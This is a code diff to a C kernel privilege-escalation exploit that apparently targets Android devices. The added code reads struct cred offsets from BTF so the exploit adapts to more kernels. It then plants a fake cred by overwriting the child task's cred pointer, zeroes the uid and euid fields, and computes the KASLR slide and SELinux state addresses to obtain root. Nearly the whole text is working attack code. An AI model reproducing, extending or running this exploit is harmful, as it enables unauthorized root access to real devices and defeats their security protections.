         unsigned long long site = u64(raw, i);
@@ -2694,6 +3286,41 @@ static int preflight_main(void)
     }
 
     /* ---- 6. environment hints ---------------------------------------- */
+    /* The layout the fake cred depends on, read from the kernel itself. */
+    {
+        struct cred_layout L = g_lay;
+
+        if (btf_fill_layout(&L))
+        {
+            pf_info("BTF layout", "/sys/kernel/btf/vmlinux unreadable - the compiled profile is used");
+        }
+        else
+        {
+            int diff = (L.uid_off != g_lay.uid_off) ||
+                       (L.euid_off != g_lay.euid_off) ||
+                       (L.cap_inh != g_lay.cap_inh) ||
+                       (L.cap_eff != g_lay.cap_eff) ||
+                       (L.securebits_off != g_lay.securebits_off) ||
+                       (L.user_off != g_lay.user_off) ||
+                       (L.task_cred_off != g_lay.task_cred_off) ||
+                       (L.cred_size != g_lay.cred_size);
+
+            snprintf(d, sizeof(d),
+                     "uid %#x->%#x cap %#x->%#x user %#x->%#x task_cred %#x->%#x sizeof(cred) %#x->%#x",
+                     g_lay.uid_off, L.uid_off, g_lay.cap_inh, L.cap_inh,
+                     g_lay.user_off, L.user_off, g_lay.task_cred_off,
+                     L.task_cred_off, g_lay.cred_size, L.cred_size);
+            pf_info("BTF layout", d);
+            pf_check("cred layout shape", layout_sane(&L),
+                     "uid < euid < securebits < cap_inheritable");
+            if (diff)
+                logf("  [PASS] the compiled profile differs from BTF - the binary uses the BTF values\n");
+            else
+                logf("  [PASS] the compiled profile matches BTF\n");
+            btf_dump_layout(&L, "btf");
+        }
+    }
+
     {
         struct stat st;
         int adb = !stat("/data/adb", &st);
@@ -2709,6 +3336,28 @@ static int preflight_main(void)
     return g_pf_fail ? 2 : 0;
 }
 
+static int btf_mode_main(void)
+{
+    struct cred_layout L = g_lay;
+
+    setvbuf(stdout, NULL, _IONBF, 0);
+    logf("==== kernel layout ====\n");
+    btf_dump_layout(&g_lay, "profile");
+    if (btf_fill_layout(&L))
+    {
+        logf("[!] /sys/kernel/btf/vmlinux unreadable or incomplete\n");
+        logf("[!] the compiled-in profile would be used as is\n");
+        return 2;
+    }
+    btf_dump_layout(&L, "btf");
+    logf("[btf] sizeof(struct cred) = %#x\n", L.cred_size);
+    if (L.uid_off != g_lay.uid_off || L.cap_inh != g_lay.cap_inh ||
+        L.task_cred_off != g_lay.task_cred_off)
+        logf("[btf] THE PROFILE DIFFERS FROM THIS KERNEL - the binary uses the BTF values\n");
+    else
+        logf("[btf] the compiled profile matches this kernel\n");
+    return 0;
+}
 int main(int argc, char **argv)
 {
     unsigned char *raw;
@@ -2734,6 +3383,8 @@ int main(int argc, char **argv)
         argc = 2;
         logf("[+] conf argument ignored, using built-in profile\n");
     }
+    if (argc > 1 && !strcmp(argv[1], "btf"))
+        return btf_mode_main();
     if (argc > 1 && (!strcmp(argv[1], "preflight") || !strcmp(argv[1], "pf")))
         return preflight_main();
 
@@ -2819,6 +3470,27 @@ int main(int argc, char **argv)
     kick_rss();
     usleep(50000);
 
+        {
+            /* The profile is only a guess about the layout; the kernel
+             * itself knows better.  When BTF is readable every offset the
+             * fake cred depends on comes from it. */
+            struct cred_layout L = g_lay;
+
+            if (!btf_fill_layout(&L))
+            {
+                if (!layout_sane(&L))
+                {
+                    logf("[!] the BTF layout is not usable; refusing to write a cred\n");
+                    btf_dump_layout(&L, "btf");
+                    return 1;
+                }
+                g_lay = L;
+                logf("[+] kernel layout taken from BTF\n");
+                btf_dump_layout(&g_lay, "btf");
+            }
+            else
+                logf("[!] BTF layout unavailable - using the compiled profile\n");
+        }
     {
         int discovered = 0;
 
@@ -2859,6 +3531,29 @@ int main(int argc, char **argv)
         return 1;
     }
     logf("[+] child=%d cred=%#llx target=%#llx\n", C, R, R + 8);
+        {
+            /* No BTF: the size the kernel asked for in the kmem trace
+             * identifies the struct cred family. */
+            const struct layout_set *s = layout_for_size(g_cred_req_seen);
+
+            if (!g_lay.from_btf && s)
+            {
+                layout_apply(s);
+                logf("[+] layout selected from the measured sizeof(cred)=%#llx\n",
+                     g_cred_req_seen);
+                btf_dump_layout(&g_lay, "sel");
+            }
+            else if (!g_lay.from_btf)
+                logf("[!] unknown sizeof(cred)=%#llx - keeping the profile\n",
+                     g_cred_req_seen);
+        }
+        if (!layout_sane(&g_lay))
+        {
+            logf("[-] the struct cred layout is not sane; refusing to continue\n");
+            btf_dump_layout(&g_lay, "bad");
+            return 1;
+        }
+
     if (leak_only)
     {
         close(go_fd);
@@ -2890,7 +3585,7 @@ int main(int argc, char **argv)
         for (int a = 0; a < 3 && !r.ok; a++)
         {
             logf("[+] plant attempt %d/3\n", a + 1);
-            run_plant(R + CRED_UID_OFF, 1, 0, &r, raw);
+            run_plant(R + g_lay.uid_off, 1, 0, &r, raw);
         }
         if (!r.ok)
             park_forever("no successful plant");
@@ -3000,7 +3695,7 @@ int main(int argc, char **argv)
  * so one zero write repairs them.
  */
 {
-    int plant_rc = stage_write_retry(g_child_task + OFF_TASK_CRED, 2,
+    int plant_rc = stage_write_retry(g_child_task + g_lay.task_cred_off, 2,
                                      "fake_cred", raw, 3, &fc);
 
     if (plant_rc < 0)
@@ -3026,11 +3721,11 @@ int main(int argc, char **argv)
             park_forever("no KASLR slide");
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
-        if (stage_write_retry(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, 3, NULL))
+        if (stage_write_retry(fc.A + (g_lay.uid_off & ~7ULL), 0, "fake_uid", raw, 3, NULL))
             park_forever("fake uid fix failed");
         /* euid shares the word with the rb_left target on this layout, so it
          * needs its own zero plant (see the cred word grid in run_plant). */
-        if (stage_write_retry(fc.A + CRED_EUID_OFF, 0, "fake_euid", raw, 3, NULL))
+        if (stage_write_retry(fc.A + (g_lay.euid_off & ~7ULL), 0, "fake_euid", raw, 3, NULL))
             park_forever("fake euid fix failed");
 
     }
@@ -3065,15 +3760,55 @@ int main(int argc, char **argv)
         else
         {
             logf("[!] child report missing (n=%zd)\n", rn);
+            {
+                int rf = open("/data/local/tmp/child_report.bin", O_RDONLY);
+
+                if (rf >= 0)
+                {
+                    struct child_report r2;
+                    ssize_t rr = read(rf, &r2, sizeof(r2));
+
+                    close(rf);
+                    if (rr == (ssize_t)sizeof(r2))
+                        logf("[!] child report from file: uid=%d euid=%d setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
+                             r2.uid, r2.euid, r2.setuid_ret, r2.setuid_errno,
+                             r2.ruid, r2.reuid, r2.rsuid);
+                    else
+                        logf("[!] child report file holds %zd bytes\n", rr);
+                }
+            }
+            {
+                int rf = open("/data/local/tmp/child_status.txt", O_RDONLY);
+
+                if (rf >= 0)
+                {
+                    char b[1024];
+                    ssize_t rr = read(rf, b, sizeof(b) - 1);
+
+                    close(rf);
+                    if (rr > 0)
+                    {
+                        b[rr] = 0;
+                        logf("[!] child status file:\n%s", b);
+                    }
+                }
+            }
         }
+
     }
 
     {
         int st = 0;
 
         if (waitpid(C, &st, 0) == C)
-            logf("[+] child exit status=%#x\n", st);
+        {
+            if (WIFEXITED(st))
+                logf("[+] child exited with code %d\n", WEXITSTATUS(st));
+            else if (WIFSIGNALED(st))
+                logf("[+] child was killed by signal %d\n", WTERMSIG(st));
+        }
     }
+
     if (g_held == 0)
         logf("[+] success condition met: all exploit plants were reclaimed\n");
     else
